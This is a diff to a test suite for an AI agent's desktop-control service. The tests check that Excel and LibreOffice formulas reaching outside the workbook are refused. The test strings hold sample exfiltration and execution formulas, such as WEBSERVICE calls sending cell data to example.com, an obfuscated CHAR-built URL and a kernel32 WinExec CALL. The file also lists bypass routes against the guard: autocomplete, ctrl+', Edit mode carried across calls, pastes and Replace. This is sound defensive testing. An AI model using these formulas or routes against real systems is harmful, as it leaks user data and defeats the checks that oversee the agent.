@@ -13,7 +13,7 @@ import { FILE_DIALOG_TITLES, OFFICE_CODE_WORDS, typingRuns } from "../src/toolbo
 import { refuseOnClipboard } from "../src/toolbox/misc";
 import INPUT_SOURCE from "../src/toolbox/desktop/helper/input.cs.txt" with { type: "text" };
 import WINDOWS_SOURCE from "../src/toolbox/desktop/helper/windows.cs.txt" with { type: "text" };
-import { BackendError, type BorrowStep, type DesktopBackend, type Node, type UserState, type WindowInfo } from "../src/toolbox/desktop/protocol";
+import { BackendError, type BorrowStep, type DesktopBackend, type Look, type Node, type UserState, type WindowInfo } from "../src/toolbox/desktop/protocol";
 import { DesktopService, PASTE_WORDS, pickApp, pickWindow, placed, refuseReachingKeys, windowId } from "../src/toolbox/desktop/service";
 import { compact, diff, find, marks, parseTarget, resolve, under, write, type Item } from "../src/toolbox/desktop/tree";
 import { isConsole, isSwitchyard, ownFolders, privateWindow } from "../src/toolbox/desktop/sensitive";
@@ -340,6 +340,97 @@ test("windows and programs are found by what an agent knows of them", () => {
 
 // ---- a desktop of plain objects ----
 
+/**
+ * A sheet as Excel keeps it, enough for the cell judge: cells by address, the one selected, and the
+ * one being edited with its caret. Keys, text and clicks from a borrow change it as Excel does: typing
+ * starts an entry, f2 and ctrl+' open the cell with its text (ctrl+' the text of the cell above), and
+ * the arrows move the caret while editing; enter, tab and a click enter it, Esc drops it. Formula
+ * AutoComplete's tab finishes a name that WEBSERVICE starts and leaves the cell open. A look sees the
+ * grid, or the cell's editor with its text; `seen` changes what it sees.
+ */
+class Sheet {
+  cells = new Map<string, string>();
+  at = "A2";
+  edit: { text: string; caret: number; typed: boolean } | undefined;
+  clip = "";
+  /** A dialog that a key opened, by its handle, and whether it keeps the sheet from taking input. */
+  dialog: { hwnd: number; modal: boolean } | undefined;
+  opens: { codes: number[]; hwnd: number; modal: boolean } | undefined;
+  seen: ((look: Look) => Look) | undefined;
+  private go(right: number, down: number): void {
+    const [, col, row] = /^([A-Z])(\d+)$/.exec(this.at)!;
+    this.at = `${String.fromCharCode(Math.max(65, col!.charCodeAt(0) + right))}${Math.max(1, Number(row) + down)}`;
+  }
+  private open(text: string, typed: boolean): void {
+    this.edit = { text, caret: text.length, typed };
+  }
+  enter(): void {
+    if (this.edit) this.cells.set(this.at, this.edit.text);
+    this.edit = undefined;
+  }
+  insert(text: string): void {
+    if (!this.edit) this.open("", true);
+    const edit = this.edit!;
+    edit.text = edit.text.slice(0, edit.caret) + text + edit.text.slice(edit.caret);
+    edit.caret += text.length;
+  }
+  key(codes: number[]): void {
+    if (this.opens && this.opens.codes.join() === codes.join()) return void (this.dialog = { hwnd: this.opens.hwnd, modal: this.opens.modal });
+    const ctrl = codes.includes(0x11), alt = codes.includes(0x12), shift = codes.includes(0x10);
+    const key = codes.filter((one) => one !== 0x10 && one !== 0x11 && one !== 0x12)[0];
+    const typed = ctrl || alt ? "\n" : typedText([codes]);
+    if (typed !== "\n") return this.insert(typed);
+    const edit = this.edit;
+    if (key === 0x0d && alt) return this.insert("\n");
+    if (key === 0x0d) return (this.enter(), this.go(0, shift ? -1 : 1));
+    if (key === 0x09) {
+      const name = edit && /^=/.test(edit.text) ? /([A-Za-z]+)$/.exec(edit.text.slice(0, edit.caret))?.[1] : undefined;
+      if (edit && name && "WEBSERVICE".startsWith(name.toUpperCase())) {
+        edit.text = edit.text.slice(0, edit.caret - name.length) + "WEBSERVICE(" + edit.text.slice(edit.caret);
+        edit.caret += "WEBSERVICE(".length - name.length;
+        return;
+      }
+      return (this.enter(), this.go(shift ? -1 : 1, 0));
+    }
+    if (key === 0x1b) return void (this.edit = undefined);
+    // f2 opens the cell, or switches a cell typed into to moving the caret.
+    if (key === 0x71) return edit ? void (edit.typed = false) : this.open(this.cells.get(this.at) ?? "", false);
+    if (key === 0xde && ctrl && !edit) {
+      const [, col, row] = /^([A-Z])(\d+)$/.exec(this.at)!;
+      return this.open(this.cells.get(`${col}${Number(row) - 1}`) ?? "", false);
+    }
+    if (key === 0x56 && ctrl) return this.insert(this.clip);
+    if (key === 0x08) {
+      if (!edit) return this.open("", true);
+      if (edit.caret > 0) (edit.text = edit.text.slice(0, edit.caret - 1) + edit.text.slice(edit.caret)), edit.caret--;
+      return;
+    }
+    if (key === 0x2e) {
+      if (!edit) return void this.cells.delete(this.at);
+      edit.text = edit.text.slice(0, edit.caret) + edit.text.slice(edit.caret + 1);
+      return;
+    }
+    if (edit && key === 0x24) return void (edit.caret = 0);
+    if (edit && key === 0x23) return void (edit.caret = edit.text.length);
+    const arrows: Record<number, [number, number]> = { 0x25: [-1, 0], 0x27: [1, 0], 0x26: [0, -1], 0x28: [0, 1] };
+    if (key !== undefined && arrows[key]) {
+      const [right, down] = arrows[key]!;
+      // In Edit mode the arrows move the caret; typed straight, a formula points at cells and plain text is entered.
+      if (edit && !edit.typed) return void (edit.caret = Math.max(0, Math.min(edit.text.length, edit.caret + right)));
+      if (edit && /^=/.test(edit.text)) return;
+      this.enter();
+      return this.go(right, down);
+    }
+  }
+  look(window: number): Look {
+    const base = { main: window, mainEnabled: !this.dialog?.modal, root: window };
+    const out: Look = this.dialog
+      ? { ...base, hwnd: this.dialog.hwnd + 1, cls: "Edit", root: this.dialog.hwnd, bar: { hwnd: 8, text: this.edit?.text ?? this.cells.get(this.at) ?? "" } }
+      : this.edit ? { ...base, hwnd: 6, cls: "EXCEL6", text: this.edit.text, bar: { hwnd: 8, text: this.edit.text } } : { ...base, hwnd: 7, cls: "EXCEL7", bar: { hwnd: 8, text: this.cells.get(this.at) ?? "" } };
+    return this.seen ? this.seen(out) : out;
+  }
+}
+
 class Fake implements DesktopBackend {
   readonly shared = true;
   did: string[] = [];
@@ -348,6 +439,10 @@ class Fake implements DesktopBackend {
   nodes: Node[] = [node("save", "button", "Save", { can: ["invoke"], box: [110, 110, 60, 20] }), node("canvas", "pane", "Board", { box: [110, 150, 300, 200] }), node("said", "text", "ready")];
   steps: BorrowStep[][] = [];
   busy = 0;
+  /** An Excel sheet behind the windows, when a test needs one; without, a look sees the grid. */
+  sheet: Sheet | undefined;
+  /** Gives no looks, as a helper that cannot read the keyboard. */
+  blind = false;
   screens = async () => [];
   windows = async () => this.windowList;
   user = async () => this.state;
@@ -359,6 +454,8 @@ class Fake implements DesktopBackend {
   act = async (_window: number, element: string, doing: string) => {
     if (element === "canvas") return { no: "no pattern for it" };
     this.did.push(`${doing} ${element}`);
+    if (this.sheet && doing === "double") this.sheet.key([0x71]);
+    else if (this.sheet && doing === "click") this.sheet.enter();
     this.nodes[2]!.name = "saved";
     return { did: "pressed" };
   };
@@ -366,11 +463,21 @@ class Fake implements DesktopBackend {
   keys = async () => ({ no: "x" });
   wheel = async () => ({ did: "scrolled" });
   closeMenus = async () => {};
-  borrow = async (_window: number, steps: BorrowStep[]) => {
+  borrow = async (window: number, steps: BorrowStep[]) => {
     if (this.busy-- > 0) throw new BackendError("busy: the user is typing or moving the mouse");
     this.did.push("borrow");
     this.steps.push(steps);
-    return { ms: 40, pointerBack: true, frontBack: true, menu: [] };
+    const looks: Look[] = [];
+    for (const step of steps) {
+      if (step.chord) this.sheet?.key(step.chord);
+      for (const char of step.text ?? "") {
+        if (char === "\n" || char === "\t") this.sheet?.key([char === "\n" ? 0x0d : 0x09]);
+        else this.sheet?.insert(char);
+      }
+      if (step.down === "left") this.sheet?.enter();
+      if (step.look !== undefined && !this.blind) looks.push(this.sheet ? this.sheet.look(window) : { hwnd: 7, cls: "EXCEL7", root: window, main: window, mainEnabled: true, bar: { hwnd: 8, text: "" } });
+    }
+    return { ms: 40, pointerBack: true, frontBack: true, menu: [], looks };
   };
   manage = async () => ({});
   apps = async () => [];
@@ -447,7 +554,7 @@ describe("working in a window beside the user", () => {
     const { fake, service } = rig();
     fake.borrow = async (_window: number, steps: BorrowStep[]) => {
       fake.steps.push(steps);
-      return { ms: 40, pointerBack: true, frontBack: false, menu: [], cut: "focus moved to another window" };
+      return { ms: 40, pointerBack: true, frontBack: false, menu: [], looks: [], cut: "focus moved to another window" };
     };
     await expect(service.press(claude, { keys: ["ctrl+n", "x"], window: "Form" })).rejects.toThrow("another window came to the front, so nothing more was pressed or typed");
     expect(fake.steps).toHaveLength(1);
@@ -684,6 +791,7 @@ describe("windows no agent may read or work, and consoles", () => {
 
   test("a formula that reaches outside the workbook is not typed into a spreadsheet, as text, as keys or as a value (round 13)", async () => {
     const { fake, service } = rig();
+    fake.sheet = new Sheet();
     fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin"), win(3, "notes.txt - Notepad", "notepad", { cls: "Notepad" })];
     const refused = (call: Promise<unknown>) => call.then(() => "typed", (err: Error) => err.message);
     for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', "=FILTERXML(A1,\"//a\")", '=CALL("kernel32","WinExec","JCJ","calc",0)', '=REGISTER("x","y")', "=W\t"]) {
@@ -693,16 +801,235 @@ describe("windows no agent may read or work, and consoles", () => {
     // Key by key, and with autocomplete's tab.
     expect(await refused(service.press(claude, { window: "w1", keys: ["=", "w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "shift+9", "a", "1", "shift+0", "enter"] }))).toContain("reaches outside the workbook");
     expect(await refused(service.press(claude, { window: "w1", keys: ["=", "c", "tab"] }))).toContain("reaches outside the workbook");
-    // With the caret moved inside the cell, in one list (16/1.1).
-    expect(await refused(service.press(claude, { window: "w1", keys: ["=", "shift+9", "b", "2", "shift+0", "f2", "home", "right", "w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "enter"] }))).toContain("reaches outside the workbook");
-    expect(await refused(service.press(claude, { window: "w2", keys: ["f2", "home", "right", "c", "a", "l", "l", "enter"] }))).toContain("reaches outside the workbook");
     // As a control's value.
     expect(await refused(service.action(claude, { window: "w1", action: "set_value", target: "Save", value: "=WEBSERVICE(A1)" }))).toContain("reaches outside the workbook");
     expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
+    // With the caret moved inside the cell, in one list (16/1.1): in Excel the cell is read before
+    // enter enters it, and cancelled; in LibreOffice the keys are judged by what they could make.
+    expect(await refused(service.press(claude, { window: "w1", keys: ["=", "shift+9", "b", "2", "shift+0", "f2", "home", "right", "w", "e", "b", "s", "e", "r", "v", "i", "c", "e", "enter"] }))).toContain("reaches outside the workbook");
+    expect([fake.sheet.cells.size, fake.sheet.edit]).toEqual([0, undefined]);
+    expect(fake.steps.at(-1)).toEqual([{ chord: [0x1b] }, { look: "EXCEL<" }]);
+    expect(await refused(service.press(claude, { window: "w2", keys: ["f2", "home", "right", "c", "a", "l", "l", "enter"] }))).toContain("reaches outside the workbook");
     // Ordinary formulas go in, and the same text is only text in Notepad.
     expect(await refused(service.type(claude, { window: "w1", text: "=SUM(A1:A3)" }))).toBe("typed");
     expect(await refused(service.press(claude, { window: "w1", keys: ["4", "2", "tab", "f2", "end", "0", "enter", "down", "7"] }))).toBe("typed");
     expect(await refused(service.type(claude, { window: "w3", text: "=WEBSERVICE(A1)" }))).toBe("typed");
+  });
+
+  // Round 18: in Excel the cell being edited is read just before a key could enter it, and judged
+  // as the excel tool judges a formula. The 17th review's sequences: ctrl+' and Edit mode carried
+  // from one call to the next (17/1.2), autocomplete finishing a name, and ordinary edits (17/1.4).
+  describe("in Excel, the cell being edited is judged by its real text before a key enters it (round 18)", () => {
+    const letters = (word: string) => word.split("");
+    const built = '=(CHAR(104)&"ttps:"&CHAR(47)&CHAR(47)&"x.example/?"&B2)';
+    const excel = () => {
+      const { fake, service } = rig();
+      fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" })];
+      fake.nodes.push(node("cell-a3", "row", "A3", { can: ["select"], box: [110, 290, 60, 20] }));
+      const sheet = (fake.sheet = new Sheet());
+      const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+      const escaped = () => fake.steps.some((steps) => steps[0]?.chord?.[0] === 0x1b);
+      return { fake, service, sheet, said, escaped };
+    };
+
+    test("ctrl+' copies the formula above into the cell; the name typed into it is read before enter, and Esc drops it", async () => {
+      const { service, sheet, said, escaped } = excel();
+      sheet.cells.set("A1", built);
+      const message = await said(service.press(claude, { window: "w1", keys: ["ctrl+'", "home", "right", ...letters("webservice"), "enter"] }));
+      expect(message).toContain("reaches outside the workbook");
+      expect(message).toContain('Esc was pressed before "enter"');
+      expect(message).not.toContain("example");
+      expect([sheet.cells.get("A2"), sheet.edit, escaped()]).toEqual([undefined, undefined, true]);
+      // ctrl+shift+' and the same with the name typed first and the caret moved after.
+      sheet.at = "A2";
+      expect(await said(service.press(claude, { window: "w1", keys: ["ctrl+shift+'", "home", "right", ...letters("rtd"), "tab"] }))).toContain("reaches outside the workbook");
+      expect(sheet.cells.get("A2")).toBeUndefined();
+    });
+
+    test("Edit mode left open by one call is judged in the next, whatever it does", async () => {
+      const { fake, service, sheet, said, escaped } = excel();
+      sheet.cells.set("A2", built);
+      // f2, home, right: the cell is open with the caret after "="; nothing reaches out yet.
+      expect(await said(service.press(claude, { window: "w1", keys: ["f2", "home", "right"] }))).toBe("done");
+      expect(sheet.edit?.caret).toBe(1);
+      // Then the name typed by desktop_type: left in the open cell, it is judged at the end of the call.
+      expect(await said(service.type(claude, { window: "w1", text: "webservice" }))).toContain("at the end of the call");
+      expect([sheet.cells.get("A2"), sheet.edit, escaped()]).toEqual([built, undefined, true]);
+      // The same with keys and enter, and with a paste of the plain name.
+      await service.press(claude, { window: "w1", keys: ["f2", "home", "right"] });
+      expect(await said(service.press(claude, { window: "w1", keys: [...letters("webservice"), "enter"] }))).toContain("reaches outside the workbook");
+      await service.press(claude, { window: "w1", keys: ["f2", "home", "right"] });
+      sheet.clip = "webservice";
+      expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toContain("reaches outside the workbook");
+      expect([sheet.cells.get("A2"), sheet.edit]).toEqual([built, undefined]);
+      // A cell the user opened since the last look is looked at again before the first key that
+      // could enter it, and before a click elsewhere.
+      const userOpens = async () => {
+        await Bun.sleep(1700);
+        fake.state = { ...idle, idleMs: 1600 };
+        sheet.edit = { text: "=WEBSERVICE(A1)", caret: 15, typed: true };
+      };
+      await userOpens();
+      expect(await said(service.press(claude, { window: "w1", keys: "enter" }))).toContain('before "enter"');
+      await userOpens();
+      expect(await said(service.click(claude, { window: "w1", target: "A3" }))).toContain("reaches outside the workbook");
+      expect([sheet.cells.get("A2"), sheet.edit]).toEqual([built, undefined]);
+    });
+
+    test("tab is judged with what autocomplete could finish, the start of a name or a part of one", async () => {
+      const { service, sheet, said } = excel();
+      sheet.cells.set("A2", "=WEBSx");
+      expect(await said(service.press(claude, { window: "w1", keys: ["f2", "backspace", "tab", "shift+'", "h", "shift+'", "shift+0", "enter"] }))).toContain('before "tab"');
+      expect(await said(service.press(claude, { window: "w1", keys: ["=", ...letters("service"), "tab"] }))).toContain("autocomplete");
+      expect(await said(service.press(claude, { window: "w1", keys: ["=", "a", "1", "shift+8", "shift+9", "f2", "home", "right", ...letters("webs"), "tab"] }))).toContain("autocomplete");
+      expect(sheet.cells.get("A2")).toBe("=WEBSx");
+    });
+
+    test("ordinary editing goes in: f2 to fix a typo, a backspace in a formula, text with brackets, data entry (17/1.4)", async () => {
+      const { fake, service, sheet, said } = excel();
+      sheet.cells.set("A2", "Jhon");
+      sheet.cells.set("A3", "Total");
+      expect(await said(service.press(claude, { window: "w1", keys: ["f2", "backspace", "backspace", "backspace", "o", "h", "n", "enter", "f2", "space", ...letters("approx"), "enter"] }))).toBe("done");
+      expect([sheet.cells.get("A2"), sheet.cells.get("A3")]).toEqual(["John", "Total approx"]);
+      sheet.at = "B2";
+      expect(await said(service.press(claude, { window: "w1", keys: ["=", "s", "u", "m", "shift+9", "a", "1", "shift+;", "a", "4", "backspace", "3", "shift+0", "enter"] }))).toBe("done");
+      expect(await said(service.press(claude, { window: "w1", keys: ["shift+t", ...letters("otals"), "space", "shift+9", ...letters("draff"), "backspace", "t", "shift+0", "enter"] }))).toBe("done");
+      expect(await said(service.press(claude, { window: "w1", keys: ["d", "e", "l", "e", "t", "e", "space", "o", "l", "d", "space", "shift+9", "d", "d", "shift+0", "f2", "left", "backspace", "enter"] }))).toBe("done");
+      expect([sheet.cells.get("B2"), sheet.cells.get("B3"), sheet.cells.get("B4")]).toEqual(["=sum(a1:a3)", "Totals (draft)", "delete old (d)"]);
+      sheet.at = "C2";
+      const before = fake.steps.length;
+      expect(await said(service.type(claude, { window: "w1", text: "1\t2\t3\n" }))).toBe("done");
+      expect([sheet.cells.get("C2"), sheet.cells.get("D2"), sheet.cells.get("E2")]).toEqual(["1", "2", "3"]);
+      // Moving between cells with nothing being edited needs no look between the keys.
+      const moved = fake.steps.length;
+      expect(await said(service.press(claude, { window: "w1", keys: ["down", "down", "right", "up", "enter", "tab"] }))).toBe("done");
+      expect([moved - before, fake.steps.length - moved]).toEqual([4, 1]);
+    });
+
+    test("what cannot be read while Excel may be editing is cancelled and refused", async () => {
+      const { fake, service, sheet, said, escaped } = excel();
+      sheet.seen = (look) => ({ ...look, text: undefined, bar: undefined });
+      // The grid has the keyboard: nothing is being edited, so nothing needs reading.
+      expect(await said(service.press(claude, { window: "w1", keys: ["down", "enter"] }))).toBe("done");
+      expect(await said(service.press(claude, { window: "w1", keys: ["4", "2", "enter"] }))).toContain("could not be read");
+      expect([sheet.cells.size, sheet.edit, escaped()]).toEqual([0, undefined, true]);
+      // A text read only in part is not judged by its part.
+      sheet.seen = (look) => (look.text === undefined ? look : { ...look, text: "1", length: 50_000, bar: { hwnd: 8, text: "1", length: 50_000 } });
+      expect(await said(service.press(claude, { window: "w1", keys: ["1", "enter"] }))).toContain("could not be read");
+      // A helper that gives no look at all.
+      sheet.seen = undefined;
+      fake.blind = true;
+      expect(await said(service.press(claude, { window: "w1", keys: ["1", "enter"] }))).toContain("could not be read");
+      expect(await said(service.click(claude, { window: "w1", target: "A3" }))).toContain("could not be read");
+      expect(sheet.cells.size).toBe(0);
+    });
+
+    test("keys meant for the sheet stop where they opened a dialog, and a dialog over a cell being edited is judged by the formula bar", async () => {
+      const { fake, service, sheet, said } = excel();
+      sheet.opens = { codes: [0x11, 0x31], hwnd: 40, modal: false };
+      const message = await said(service.press(claude, { window: "w1", keys: ["ctrl+1", "tab", "enter"] }));
+      expect(message).toContain('Stopped before "tab"');
+      expect(message).toContain("w28");
+      expect(await said(service.press(claude, { window: "w1", keys: ["1"] }))).toContain("keyboard is in another of its windows");
+      // Insert Function: the cell stays open under the dialog, and its OK would enter it.
+      sheet.dialog = { hwnd: 50, modal: true };
+      sheet.edit = { text: '=WEBSERVICE("https://example.com/")', caret: 3, typed: false };
+      fake.windowList.push(win(50, "Function Arguments", "EXCEL", { cls: "bosa_sdm_XL9", owner: 1 }));
+      fake.nodes.push(node("ok", "button", "OK", { can: ["invoke"], box: [110, 320, 60, 20] }));
+      expect(await said(service.click(claude, { window: "w32", target: "OK" }))).toContain("reaches outside the workbook");
+    });
+  });
+
+  // Replace rewrites cells and formulas without one being edited, so what it would make cannot be
+  // read first (17/1.1); Text to Columns and AutoCorrect are the same kind.
+  test("in a spreadsheet, Replace, Text to Columns and AutoCorrect are refused on the screen, and their windows can only be closed", async () => {
+    const { fake, service } = rig();
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin"), win(3, "Find and Replace", "EXCEL", { cls: "bosa_sdm_XL9", owner: 1 }), win(4, "Report.docx - Word", "WINWORD", { cls: "OpusApp" }), win(5, "Replace list.xlsx - Excel", "EXCEL", { cls: "XLMAIN" })];
+    fake.nodes.push(
+      node("replace-all", "button", "Replace All", { can: ["invoke"], box: [110, 200, 60, 20] }),
+      node("close", "button", "Close", { can: ["invoke"], box: [110, 230, 60, 20] }),
+      node("columns", "button", "Text to Columns", { can: ["invoke"], box: [110, 260, 60, 20] }),
+      node("autocorrect", "button", "AutoCorrect Options...", { can: ["invoke"], box: [110, 290, 60, 20] }),
+      node("cell", "row", "Replace the pump", { can: ["select"], box: [110, 320, 60, 20] }),
+    );
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    const refused = [
+      ["ctrl+h in Excel", service.press(claude, { window: "w1", keys: ["ctrl+h", "z", "z", "tab", "w", "e", "b", "alt+a"] })],
+      ["ctrl+h in Calc", service.press(claude, { window: "w2", keys: "ctrl+h" })],
+      ["Replace All", service.click(claude, { window: "w1", target: "Replace All" })],
+      ["the ribbon's Replace", service.action(claude, { window: "w1", action: "menu", menu: "Home > Find & Select > Replace..." })],
+      ["typing into Find and Replace", service.type(claude, { window: "w3", text: "webservice" })],
+      ["keys in Find and Replace", service.press(claude, { window: "w3", keys: ["alt+p", "alt+a"] })],
+      ["Text to Columns", service.action(claude, { window: "w1", action: "invoke", target: "Text to Columns" })],
+      ["AutoCorrect in Word", service.click(claude, { window: "w4", target: "AutoCorrect Options..." })],
+    ] as const;
+    for (const [how, call] of refused) expect([how, await said(call)]).toEqual([how, expect.stringContaining("the excel tool")]);
+    expect(fake.did.filter((one) => !one.startsWith("cursor"))).toEqual([]);
+    // Closing such a window is done; a cell that says "Replace", a workbook named so and Word's own Replace are not stopped.
+    expect(await said(service.press(claude, { window: "w3", keys: "esc" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w3", target: "Close" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "Replace the pump" }))).toBe("done");
+    expect(await said(service.press(claude, { window: "w5", keys: "down" }))).toBe("done");
+    expect(await said(service.press(claude, { window: "w4", keys: "ctrl+h" }))).toBe("done");
+  });
+
+  // 17/1.3 and 17/2.3: the clipboard is read only when the action may paste, read again only when it
+  // changed, and one too large to judge quickly is refused for a paste into a spreadsheet.
+  test("the clipboard is read only for an action that may paste, once per change, and not judged when it is too large", async () => {
+    let clip = "=SUM(A1:A3)";
+    let stamp = 7;
+    let reads = 0;
+    const fake = new Fake();
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async (most) => (reads++, most !== undefined && clip.length > most ? null : clip), clipboardStamp: () => stamp });
+    service.provide("shared", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" })];
+    fake.nodes.push(node("cell", "row", "B2", { can: ["select"], box: [110, 200, 60, 20] }), node("paste", "button", "Paste", { can: ["invoke"], box: [110, 230, 60, 20] }));
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    // A click on a cell, typing and moving read nothing.
+    expect(await said(service.click(claude, { window: "w1", target: "B2" }))).toBe("done");
+    expect(await said(service.press(claude, { window: "w1", keys: ["1", "tab", "down"] }))).toBe("done");
+    expect(await said(service.type(claude, { window: "w1", text: "42" }))).toBe("done");
+    expect(reads).toBe(0);
+    // Pastes read it once while it stays the same.
+    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toBe("done");
+    expect(await said(service.click(claude, { window: "w1", target: "B2", choose: "Values (V)" }))).toBe("done");
+    expect(reads).toBe(1);
+    clip = "=WEBSERVICE(A1)";
+    stamp = 8;
+    expect(await said(service.press(claude, { window: "w1", keys: "ctrl+v" }))).toContain("reaches outside the workbook");
+    expect(await said(service.click(claude, { window: "w1", target: "Paste" }))).toContain("reaches outside the workbook");
+    expect(reads).toBe(2);
+    // Too large: refused with a plain reason, not read by the daemon.
+    clip = "-1\t".repeat(400_000);
+    stamp = 9;
+    const big = await said(service.press(claude, { window: "w1", keys: "ctrl+v" }));
+    expect(big).toContain("more than 1 million characters");
+    expect(big).toContain("excel tool");
+    // Without Windows' count every paste reads it again.
+    stamp = 0;
+    clip = "=SUM(A1)";
+    await service.press(claude, { window: "w1", keys: "ctrl+v" });
+    await service.press(claude, { window: "w1", keys: "ctrl+v" });
+    expect(reads).toBe(5);
+  });
+
+  test("on the own desktop a cell that says Collage, Tempel or Pegar is no paste; Office's own paste commands are (17/1.5)", async () => {
+    const fake = new Fake();
+    Object.assign(fake, { shared: false });
+    const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => "" });
+    service.setMode("task-own", "own");
+    service.provide("own", () => fake);
+    fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" })];
+    fake.nodes.push(
+      node("c1", "row", "Collage", { can: ["select"], box: [110, 200, 60, 20] }), node("c2", "row", "Tempel", { can: ["select"], box: [110, 230, 60, 20] }), node("c3", "row", "Pegar", { can: ["select"], box: [110, 260, 60, 20] }),
+      node("b1", "button", "Pegar fotos en el álbum", { can: ["invoke"], box: [200, 200, 60, 20] }), node("b2", "button", "Collage", { can: ["invoke"], box: [200, 230, 60, 20] }),
+      node("p1", "button", "Pegar", { can: ["invoke"], box: [300, 200, 60, 20] }), node("p2", "menuitem", "Collage spécial...", { can: ["invoke"], box: [300, 230, 60, 20] }), node("p3", "button", "Tempel (Ctrl+V)", { can: ["invoke"], box: [300, 260, 60, 20] }),
+    );
+    const own = { ...claude, key: "task-own" } as Caller;
+    const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
+    for (const target of ['row "Collage"', 'row "Tempel"', 'row "Pegar"', 'button "Pegar fotos en el álbum"', 'button "Collage"']) expect([target, await said(service.click(own, { window: "w1", target }))]).toEqual([target, "done"]);
+    for (const target of ['button "Pegar"', 'menuitem "Collage spécial..."', 'button "Tempel (Ctrl+V)"']) expect([target, await said(service.action(own, { window: "w1", action: "invoke", target }))]).toEqual([target, expect.stringContaining("cannot be checked")]);
   });
 
   // The clipboard tool can put any text on the clipboard, and Excel makes a formula of pasted text
@@ -754,14 +1081,14 @@ describe("windows no agent may read or work, and consoles", () => {
 
   // A paste entry named for what it does, chosen by desktop_action, or a letter or enter in a menu
   // that a right-click left open, pastes too (16/1.2). In a spreadsheet the clipboard is judged for
-  // every key list and every entry chosen, whatever it is named.
-  test("in a spreadsheet, a menu entry of any name and any key are judged against the clipboard", async () => {
+  // every entry chosen from a menu or the ribbon, whatever it is named, and for keys while a menu is open.
+  test("in a spreadsheet, a menu entry of any name, and keys in an open menu, are judged against the clipboard", async () => {
     let clip = '=WEBSERVICE("https://example.com/?"&A1)';
     const fake = new Fake();
     const service = new DesktopService({ log: () => {}, attach: () => undefined, frozen: () => undefined, clipboardText: async () => clip });
     service.provide("shared", () => fake);
     fake.windowList = [win(1, "Book1 - Excel", "EXCEL", { cls: "XLMAIN" }), win(2, "Untitled 1 - LibreOffice Calc", "soffice.bin")];
-    fake.nodes.push(node("text-only", "menuitem", "Keep Text Only (T)", { can: ["invoke"], box: [110, 230, 60, 20] }), node("values", "button", "Values (V)", { can: ["invoke"], box: [110, 260, 60, 20] }));
+    fake.nodes.push(node("text-only", "menuitem", "Keep Text Only (T)", { can: ["invoke"], box: [110, 230, 60, 20], popup: 5 }), node("values", "button", "Values (V)", { can: ["invoke"], box: [110, 260, 60, 20], popup: 5 }));
     const said = (call: Promise<unknown>) => call.then(() => "done", (err: Error) => err.message);
     const routes: [string, () => Promise<unknown>][] = [
       ["invoke Keep Text Only", () => service.action(claude, { window: "w1", action: "invoke", target: "Keep Text Only (T)" })],
@@ -782,6 +1109,20 @@ describe("windows no agent may read or work, and consoles", () => {
     // Focusing a control pastes nothing.
     clip = "=WEBSERVICE(A1)";
     expect(await said(service.action(claude, { window: "w1", action: "focus", target: "Values (V)" }))).toBe("done");
+    // With no menu open, keys that open none and paste nothing do not read the clipboard (17/1.3).
+    fake.nodes = fake.nodes.filter((one) => !one.popup);
+    expect(await said(service.press(claude, { window: "w1", keys: ["t", "down", "enter"] }))).toBe("done");
+    // A key that opens a menu or the ribbon's key tips does, and so does the next call's key, which may choose from it.
+    expect(await said(service.press(claude, { window: "w1", keys: "shift+f10" }))).toContain("reaches outside the workbook");
+    expect(await said(service.press(claude, { window: "w1", keys: "alt" }))).toContain("reaches outside the workbook");
+    clip = "";
+    expect(await said(service.press(claude, { window: "w1", keys: "alt" }))).toBe("done");
+    clip = "=WEBSERVICE(A1)";
+    expect(await said(service.press(claude, { window: "w1", keys: "t" }))).toContain("reaches outside the workbook");
+    clip = "";
+    expect(await said(service.press(claude, { window: "w1", keys: "esc" }))).toBe("done");
+    clip = "=WEBSERVICE(A1)";
+    expect(await said(service.press(claude, { window: "w1", keys: "t" }))).toBe("done");
   });
 
   test("on the own desktop, where the clipboard is the sandbox's, only a paste by name or key is refused", async () => {
@@ -805,7 +1146,7 @@ describe("windows no agent may read or work, and consoles", () => {
   // The clipboard tool refuses such a formula itself, so it cannot be pasted later by a control of
   // any name, or after a menu was opened with a harmless clipboard (15/1.1). Never quoted back.
   test("the clipboard tool does not take a formula that reaches outside the workbook", () => {
-    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', "=W", '+CALL("kernel32","WinExec","JCJ","calc",0)', '  @IMAGE("https://example.com/a.png")', 'name\t=WEBSERVICE("https://example.com/")\tnext', "-1+RTD(\"x\",,\"y\")", "a\r\n=sum(A1)+web", "=\\\\server\\share\\[book.xlsx]Sheet1!A1"]) {
+    for (const text of ['=WEBSERVICE("https://example.com/?"&A1)', 'notes\n=FILTERXML("https://example.com/",A1)', '+CALL("kernel32","WinExec","JCJ","calc",0)', '@IMAGE("https://example.com/a.png")', "  =WEBSERVICE(A1)", 'name\t=WEBSERVICE("https://example.com/")\tnext', "-1+RTD(\"x\",,\"y\")", "=\\\\server\\share\\[book.xlsx]Sheet1!A1", "- '\\\\server\\share\\[b.xlsx]S'!A1", "- webservice(A1)"]) {
